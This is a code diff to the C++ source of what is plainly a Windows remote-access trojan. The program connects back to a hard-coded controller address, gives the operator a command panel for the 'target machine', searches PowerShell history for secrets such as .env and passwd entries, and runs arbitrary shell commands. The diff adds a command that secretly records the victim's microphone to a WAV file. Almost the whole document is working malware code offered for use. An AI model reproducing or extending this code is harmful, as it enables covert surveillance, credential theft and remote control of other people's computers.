@@ -12,6 +12,7 @@
 #include <urlmon.h>
 #include <sstream>
 #include <iomanip>
+#include <mmsystem.h>
 
 #pragma comment(lib, "Shell32.lib")
 #pragma comment(lib, "ws2_32.lib")
@@ -37,7 +38,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.32");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.13");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -86,6 +87,7 @@ int main() {
     addRow("histenum", "List keywords (.env/passwd...) from PS history");
     addRow("getip", "List all IP interfaces on the target machine");
     addRow("wallpaper <path>", "set wallpaper on target machine");
+    addRow("record <sec>", "record mic for x sec and save to a .wav");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -718,6 +720,49 @@ int main() {
             continue;            
         }
 
+        if (cleanCommand.rfind("record", 0) == 0) {
+            string eMsg = "[-] usage: record <secondsToRecord>\r\n";
+            string prompt = returnPrompt();
+            int secondsToRecord;
+
+            if (cleanCommand.length() > 7 && cleanCommand[6] == ' ') {
+                string secStr = cleanCommand.substr(7);
+                try {
+                    secondsToRecord = stoi(secStr);
+                    if (secondsToRecord <= 0) {
+                        throw invalid_argument("Must be positive");
+                    }
+
+                } catch (const exception&) {
+                    send(sock, eMsg.c_str(), eMsg.length(), 0);
+                    send(sock, prompt.c_str(), prompt.length(), 0);
+                    continue;
+                }
+            }
+
+            string waitMsg = "[*] recording mic for " + to_string(secondsToRecord) + " seconds....\r\n";
+            MCIERROR eCode;
+            try {  
+                eCode = mciSendStringA("open new type waveaudio alias recsound", NULL, 0, NULL);
+                eCode = mciSendStringA("record recsound", NULL, 0, NULL);
+                send(sock, waitMsg.c_str(), waitMsg.length(), 0);
+                Sleep((secondsToRecord + 1) * 1000);
+                eCode = mciSendStringA("stop recsound", NULL, 0, NULL);
+                eCode = mciSendStringA("save recsound rec.wav", NULL, 0, NULL);
+                eCode = mciSendStringA("close recsound", NULL, 0, NULL);
+            } catch (exception) {
+                eMsg = "[-] failed to record mic\r\n";
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            eMsg = "[+] successfully recorded mic! saved to rec.wav\r\n";
+            send(sock, eMsg.c_str(), eMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -805,6 +850,7 @@ string returnCommandPannel() {
     addRow("histenum", "List keywords (.env/passwd...) from PS history");
     addRow("getip", "List all IP interfaces on the target machine");
     addRow("wallpaper <path>", "set wallpaper on target machine");
+    addRow("record <sec>", "record mic audio for x sec and save it to a .wav");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
